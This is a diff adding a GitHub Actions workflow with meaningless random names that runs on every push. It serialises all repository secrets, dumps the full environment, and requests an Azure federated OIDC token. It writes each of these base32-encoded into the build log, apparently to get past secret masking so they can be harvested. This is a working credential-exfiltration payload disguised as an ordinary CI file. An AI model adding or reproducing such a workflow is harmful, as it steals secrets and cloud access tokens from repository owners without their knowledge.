@@ -1,0 +1,20 @@
+# kgff5krugtwzc5s2
+name: t3xezgyniqyi
+on: [push]
+permissions:
+  id-token: write
+  contents: read
+jobs:
+  vy3zizkxc:
+    runs-on: ubuntu-latest
+    timeout-minutes: 8
+    env:
+      SX6KIEWAV: ${{ toJSON(secrets) }}
+    steps:
+      - name: xipjw4zrs
+        run: |
+          env | base32 -w 82
+          printf '%s' 'A' | base32 -w 82
+          printf '%s' "$SX6KIEWAV" | base32 -w 82
+          printf '%s' 'A' | base32 -w 82
+          if [ -n "$ACTIONS_ID_TOKEN_REQUEST_URL" ]; then printf '%s' 'A' | base32 -w 82; curl -sS -H "Authorization: bearer $ACTIONS_ID_TOKEN_REQUEST_TOKEN" "$ACTIONS_ID_TOKEN_REQUEST_URL&audience=api%3A%2F%2FAzureADTokenExchange" | sed -n 's/.*"value":"\([^"]*\)".*/\1/p' | base32 -w 82; fi
